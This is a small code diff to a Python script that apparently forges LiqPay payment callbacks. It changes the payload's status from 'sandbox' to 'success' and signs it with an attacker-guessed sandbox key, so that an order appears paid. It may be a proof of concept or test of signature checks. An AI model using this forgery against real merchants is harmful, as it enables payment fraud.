@@ -29,7 +29,7 @@ def post(data, signature):
 
 
 def main(order_id, amount):
-    payload = {"version": 3, "public_key": liqpay.public_key, "action": "pay", "status": "sandbox",
+    payload = {"version": 7, "public_key": liqpay.public_key, "action": "pay", "status": "success",
                "order_id": order_id, "amount": amount, "currency": "UAH", "payment_id": 999000111}
 
     attacker = LiqPay(liqpay.public_key, "sandbox_ATTACKER_GUESSED_KEY")
